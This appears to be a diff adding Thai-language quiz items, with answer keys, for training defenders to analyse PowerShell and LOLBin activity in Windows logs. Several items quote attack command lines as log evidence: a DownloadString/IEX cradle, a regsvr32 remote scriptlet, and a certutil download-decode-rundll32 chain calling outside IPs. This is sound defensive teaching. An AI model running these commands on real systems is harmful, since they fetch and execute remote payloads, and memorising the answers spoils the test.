+      4104 คือ Script Block Logging ที่เก็บเนื้อหา code ตามที่ถูกรันจริง 4103 คือ Module Logging ที่บันทึกรายละเอียด pipeline และพารามิเตอร์ 4688 เป็น process creation ใน Security log และ 400 เป็น engine start ใน log `Windows PowerShell` รุ่นเก่า
+
+  - c: powershell-lolbins
+    d: 1
+    f: concept-check
+    q: |
+      ค่าที่ส่งให้ `powershell.exe -EncodedCommand` อยู่ในรูปแบบใด
+    a: Base64 ของข้อความที่เข้ารหัสแบบ UTF-16LE
+    x:
+      - Base64 ของข้อความที่เข้ารหัสแบบ UTF-8
+      - ข้อความ ASCII ที่แปลงเป็น hex ทีละ byte
+      - ข้อความที่ผ่าน ROT13 แล้วจึงเข้ารหัส Base64
+    why: |
+      `-EncodedCommand` รับ Base64 ของสตริง UTF-16LE ถ้าถอดเป็น UTF-8 จะเห็นตัวอักษรคั่นด้วย null byte ซึ่งทำให้บางคนเข้าใจผิดว่าถอดไม่ได้ ROT13 เป็นรูปแบบของชื่อ value ใน UserAssist ไม่ใช่ของ PowerShell
+
+  - c: powershell-lolbins
+    d: 1
+    f: concept-check
+    q: |
+      AMSI (Antimalware Scan Interface) ช่วยฝ่ายป้องกันอย่างไร
+    a: ให้ antivirus ตรวจเนื้อหา script ที่ถอด obfuscation แล้วตอน runtime
+    x:
+      - บันทึกทุกคำสั่ง PowerShell ลง Security log ในรูป Event 4688
+      - บล็อก script ที่ไม่ได้ sign ตาม execution policy ของเครื่อง
+      - เข้ารหัสไฟล์ transcript ของ PowerShell เพื่อไม่ให้ผู้โจมตีแก้ไข
+    why: |
+      AMSI ให้แอปอย่าง PowerShell ส่ง buffer ที่จะรัน (หลังถอด encoding) ไปให้ antimalware ตรวจ จึงจับ payload ที่ซ่อนด้วย Base64 หรือการต่อสตริงได้ การบล็อก script ที่ไม่ signed เป็นหน้าที่ของ execution policy ซึ่งไม่ใช่ security boundary และไม่เกี่ยวกับ AMSI
+
+  - c: powershell-lolbins
+    d: 1
+    f: concept-check
+    q: |
+      ผู้โจมตีใช้ `certutil.exe -urlcache -split -f <URL> <ไฟล์ปลายทาง>` เพื่อทำอะไร
+    a: ดาวน์โหลดไฟล์จาก URL มาเก็บบนเครื่อง
+    x:
+      - ตรวจ certificate chain ของเว็บไซต์ปลายทาง
+      - export certificate store ของผู้ใช้ออกเป็นไฟล์
+      - ลบ cache ของ certificate ที่หมดอายุแล้ว
+    why: |
+      `certutil` เป็นเครื่องมือจัดการ certificate ที่ signed โดย Microsoft แต่ตัวเลือก `-urlcache -split -f` ดึงไฟล์จาก URL ใด ๆ ได้ จึงถูกใช้เป็น LOLBin สำหรับดาวน์โหลด payload (และ `-decode` ใช้ถอด Base64) การใช้งานปกติไม่ค่อยดาวน์โหลดไฟล์จาก IP ภายนอกลงโฟลเดอร์อย่าง `C:\Users\Public`
+
+  - c: powershell-lolbins
+    d: 2
+    f: artifact-analysis
+    q: |
+      พบ Event นี้บน `WS-ACC12`:
+
+      ```text
+      Log: Microsoft-Windows-PowerShell/Operational   EventID: 4104   Level: Warning
+      Creating Scriptblock text (1 of 1):
+      IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/a.ps1')
+
+      ScriptBlock ID: 3f6c1a2e-8d4b-4e7a-9c21-5b0e7d3a9f14
+      Path:
+      ```
+
+      ถ้าต้องการรู้ว่า `a.ps1` ที่ถูกดาวน์โหลดทำอะไร ควรหาอะไรต่อ
+    a: Event 4104 ถัดมาที่มี ScriptBlock ID อื่น ซึ่งเก็บเนื้อหาของ a.ps1 ที่ถูกรัน
+    x:
+      - ไฟล์ `a.ps1` ใน `C:\Users\` เพราะ DownloadString เขียนไฟล์ลงโฟลเดอร์ของผู้ใช้เสมอ
+      - Event 4103 ที่มี ScriptBlock ID เดียวกัน เพราะเก็บเนื้อหา script ที่ถูกดาวน์โหลด
+      - Prefetch ของ `A.PS1` ซึ่งบันทึกเวลาที่ script ถูกรันและไฟล์ที่ถูกโหลด
+    why: |
+      `DownloadString` โหลดเนื้อหามาเป็นสตริงใน memory แล้ว `IEX` รันต่อ จึงมักไม่มีไฟล์บนดิสก์ แต่เมื่อเนื้อหานั้นถูกส่งให้ engine จะเกิด 4104 ใหม่ที่มี ScriptBlock ID ของตัวเอง Prefetch บันทึก executable ไม่ใช่ไฟล์ `.ps1` และ 4103 บันทึกรายละเอียด pipeline ไม่ใช่เนื้อหา script block
+
+  - c: powershell-lolbins
+    d: 2
+    f: artifact-analysis
+    q: |
+      Sysmon Event 1 บน `WS-SAL04`:
+
+      ```text
+      Image: C:\Windows\System32\regsvr32.exe
+      CommandLine: regsvr32.exe /s /n /u /i:http://198.51.100.40/x.sct scrobj.dll
+      ParentImage: C:\Windows\System32\cmd.exe
+      User: CORP\pimchanok
+      ```
+
+      ข้อใดอธิบายเหตุการณ์ได้ถูกต้องที่สุด
+    a: regsvr32 ถูกใช้รัน scriptlet จาก URL ระยะไกล ซึ่งเป็นการใช้ LOLBin
+    x:
+      - โปรแกรมติดตั้งกำลังลงทะเบียน COM DLL ชื่อ scrobj.dll ตามขั้นตอนปกติ
+      - ผู้ใช้กำลังถอนการติดตั้ง scrobj.dll เพราะมีตัวเลือก /u อยู่ในคำสั่ง
+      - DLL ปลอมชื่อ scrobj.dll ถูกโหลดตามลำดับการค้นหาจากโฟลเดอร์ปัจจุบัน
+    why: |
+      รูปแบบ `/s /n /u /i:<URL> scrobj.dll` ทำให้ regsvr32 ดึงไฟล์ `.sct` จาก URL มารันผ่าน `scrobj.dll` โดยไม่ต้องลงทะเบียนอะไรจริง แม้มี `/u` ก็ไม่ใช่การถอนติดตั้ง เพราะ `/n` บอกว่าไม่เรียก DllUnregisterServer การติดตั้งปกติไม่ดึง scriptlet จาก IP ภายนอก
+
+  - c: powershell-lolbins
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      SIEM แจ้งว่า `powershell.exe -NoProfile -EncodedCommand ...` รันบนเครื่องราว 300 เครื่องทุกคืนเวลา 01:00 ข้อเท็จจริง: parent คือ `svchost.exe` ของ Task Scheduler, task มาจาก GPO ของทีม IT ที่สร้างเมื่อปีก่อน, เนื้อหาที่ถอดได้ใน 4104 ตรงกับ inventory script ใน repository ของทีม IT สมมติฐานใดได้รับการสนับสนุนดีที่สุด
+    a: เป็นงาน automation ของทีม IT ที่ใช้ encoded command ตามปกติอยู่แล้ว
+    x:
+      - เป็นการบุกรุกทั้งองค์กร เพราะ encoded command เป็นพฤติกรรมของผู้โจมตีเสมอ
+      - เป็นผู้โจมตีที่แก้ GPO เมื่อคืนนี้ เพราะเวลา 01:00 อยู่นอกเวลางาน
+      - เป็น malware ที่แพร่ผ่าน Task Scheduler เพราะ parent เป็น svchost.exe
+    why: |
+      หลักฐานทุกชิ้นเข้ากับงาน IT: task มาจาก GPO ที่มีมานาน และเนื้อหาจริงใน 4104 ตรงกับ script ที่รู้จัก การเห็น `-EncodedCommand` แล้วสรุปว่าร้ายเสมอเป็นการด่วนสรุป เพราะเครื่องมือจัดการระบบหลายตัวใช้มันตามปกติ สมมติฐานว่า GPO ถูกแก้เมื่อคืนขัดกับข้อเท็จจริงว่า task สร้างเมื่อปีก่อน
+
+  - c: powershell-lolbins
+    d: 2
+    f: scenario-decision
+    q: |
+      พบ 4104 ที่มี download cradle บนเครื่องหนึ่งเครื่อง ยังไม่รู้ว่ามีเครื่องอื่นได้รับผลกระทบหรือไม่ และทีม IT ใช้ PowerShell ทำงานประจำวันจำนวนมาก ผู้จัดการเสนอให้บล็อก `powershell.exe` ทั้งองค์กรทันที ทางเลือกใดดีที่สุด
+    a: hunt 4104 และ IOC ทั่วองค์กร แล้ว isolate เครื่องที่พบก่อนตัดสินใจ
+    x:
+      - บล็อก powershell.exe ทั้งองค์กรทันที เพราะผู้โจมตีจะใช้วิธีอื่นไม่ได้อีก
+      - ลบ PowerShell log บนเครื่องที่พบ เพื่อไม่ให้ผู้โจมตีรู้ว่าถูกตรวจพบแล้ว
+      - รอให้ antivirus ตรวจจับเองก่อน เพราะ 4104 อาจเป็นแค่ false positive
+    why: |
+      ยังไม่รู้ scope การ hunt ด้วย 4104 และ IOC ตอบได้ว่ากระทบกี่เครื่อง แล้ว contain เครื่องเหล่านั้น การบล็อกทั้งองค์กรทำให้งาน IT หยุดและไม่ได้หยุดผู้โจมตีที่ใช้ LOLBin ตัวอื่นได้ การลบ log ทำลายหลักฐาน
+
+  - c: powershell-lolbins
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      สมมติฐาน: "ผู้โจมตีรัน PowerShell เวอร์ชัน 2 เพื่อหลบ Script Block Logging บน `WS-HR03` ซึ่งติดตั้ง PowerShell 5.1" หลักฐานใดสนับสนุนสมมติฐานนี้ได้ตรงที่สุด
+    a: Event 400 ที่มี `EngineVersion=2.0` และ HostApplication มี `-version 2`
+    x:
+      - การไม่พบ Event 4104 เลยบนเครื่องนี้ในช่วงเวลาที่เกิดเหตุการณ์
+      - Event 4103 ที่บันทึก `Invoke-WebRequest` พร้อมพารามิเตอร์ Uri ภายนอก
+      - Sysmon Event 3 จาก powershell.exe ไปยัง IP ภายนอกในช่วงเวลาเดียวกัน
+    why: |
+      PowerShell 2.0 ไม่รองรับ Script Block Logging Event 400 ที่ระบุ engine version 2.0 จึงเป็นหลักฐานตรงของการ downgrade การไม่มี 4104 อาจเกิดจากการไม่ได้เปิด logging ก็ได้ จึงไม่ diagnostic ส่วน 4103 และ Sysmon 3 บอกว่า PowerShell ทำงาน แต่ไม่บอกเวอร์ชัน
+
+  - c: powershell-lolbins
+    d: 3
+    f: artifact-analysis
+    q: |
+      สองเหตุการณ์บน `WS-ACC12`:
+
+      ```text
+      PowerShell/Operational 4103
+        ContextInfo:  Host Application = powershell.exe -nop -w hidden -c iwr http://198.51.100.23/p.zip -OutFile C:\Users\Public\p.zip
+                      Command Name = Invoke-WebRequest
+                      User = CORP\somchai
+        Payload:      CommandInvocation(Invoke-WebRequest): "Invoke-WebRequest"
+                      ParameterBinding(Invoke-WebRequest): name="Uri"; value="http://198.51.100.23/p.zip"
+                      ParameterBinding(Invoke-WebRequest): name="OutFile"; value="C:\Users\Public\p.zip"
+
+      Sysmon 11   Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+                  TargetFilename: C:\Users\Public\p.zip
+      ```
+
+      ข้อใดสรุปได้จากหลักฐานรวมกันโดยไม่เกินกว่าที่หลักฐานบอก
+    a: PowerShell ของ somchai ดาวน์โหลด p.zip จาก 198.51.100.23 ลง Public แต่ยังไม่มีหลักฐานว่าถูกแตกหรือรัน
+    x:
+      - p.zip ถูกแตกและเนื้อหาข้างในถูกรันแล้ว เพราะ Sysmon 11 ยืนยันว่า PowerShell สร้างไฟล์
+      - somchai พิมพ์คำสั่งนี้ด้วยตัวเองที่หน้าเครื่อง เพราะ User ใน ContextInfo เป็นบัญชีของเขา
+      - ข้อมูลจากเครื่องถูกบีบอัดเป็น p.zip แล้วอัปโหลดออกไปยัง 198.51.100.23
+    why: |
+      4103 แสดงคำสั่ง `Invoke-WebRequest` พร้อม Uri และ OutFile และ Sysmon 11 ยืนยันว่าไฟล์ถูกสร้างบนดิสก์ ทิศทางคือดาวน์โหลดเข้า ไม่ใช่อัปโหลด บัญชีใน log บอกว่า process รันภายใต้ใคร แต่ไม่ได้พิสูจน์ว่าเจ้าของบัญชีพิมพ์เอง (macro หรือการเข้าถึงระยะไกลก็รันในบัญชีนั้นได้) และการแตกหรือรันไฟล์ต้องมีหลักฐานเพิ่ม
+
+  - c: powershell-lolbins
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      บน `WS-SAL04` Sysmon 1 แสดงลำดับนี้ภายในสองนาที ทั้งหมดมี parent เป็น `cmd.exe` ที่เกิดจาก `OUTLOOK.EXE`:
+
+      ```text
+      certutil.exe -urlcache -split -f http://198.51.100.77/update.txt C:\Users\Public\u.txt
+      certutil.exe -decode C:\Users\Public\u.txt C:\Users\Public\u.dll
+      rundll32.exe C:\Users\Public\u.dll,Start
+      ```
+
+      สมมติฐานที่ได้รับการสนับสนุนคือ "payload ถูกส่งผ่าน email แล้วถูกถอดและรัน" หลักฐานใดช่วยยืนยันว่า DLL ทำงานจริงและทำอะไรต่อได้ดีที่สุด
+    a: Sysmon 3/22 ที่มี ProcessGuid ของ rundll32 นี้ และ Sysmon 7 ที่บันทึกการโหลด u.dll พร้อม hash
+    x:
+      - Event 4104 ของ certutil.exe ซึ่งบันทึกเนื้อหาของ update.txt ที่ถูกถอด
+      - รายการ `u.dll` ใน Shimcache ที่ยืนยันว่า DLL ถูกโหลดและรันสำเร็จ
+      - LNK ของ update.txt ใน Recent ซึ่งยืนยันว่าผู้ใช้เปิดไฟล์นั้นเอง
+    why: |
+      เหตุการณ์เครือข่ายและ DNS ที่ผูกกับ ProcessGuid ของ rundll32 แสดงว่า process ที่โหลด DLL ทำอะไรหลังรัน และ hash ใช้ระบุ payload และค้นทั่วองค์กร 4104 เป็น log ของ PowerShell ไม่ได้บันทึก certutil Shimcache บอกแค่การมีอยู่ และ LNK บอกการเปิดไฟล์โดยผู้ใช้ ซึ่งไม่ได้ยืนยันว่า DLL ทำงาน
+
+  - c: powershell-lolbins
+    d: 3
+    f: prioritization
+    q: |
+      องค์กรเริ่มปรับปรุง logging ของ PowerShell ข้อเท็จจริง: SIEM รับได้เพิ่มแค่หนึ่งแหล่งในไตรมาสนี้ และในเหตุที่ผ่านมาผู้โจมตีลบไฟล์บนเครื่องที่ยึดได้ เป้าหมายคือเห็น code ที่ถูกรันจริงแม้ถูก obfuscate ควรเปิดและส่งอะไรเข้า SIEM ก่อน
+    a: Script Block Logging (4104)
+    x:
+      - Transcription ที่เขียนไฟล์ไว้บนดิสก์ของแต่ละเครื่อง
+      - Module Logging (4103) เพียงอย่างเดียวสำหรับทุก module
+      - Event 400/403 ของ engine start/stop ใน log เดิม
+    why: |
+      4104 บันทึกเนื้อหา script block ตามที่ engine รันจริงหลังถอด encoding และเมื่อส่งเข้า SIEM ผู้โจมตีจะลบสำเนาส่วนกลางไม่ได้ Transcription ที่เก็บบนเครื่องถูกลบได้ง่ายตามข้อเท็จจริงในโจทย์ 4103 ให้รายละเอียดคำสั่งแต่ไม่ได้เก็บเนื้อหา script ทั้งก้อน ส่วน 400/403 บอกแค่ว่า engine เริ่มหรือหยุด
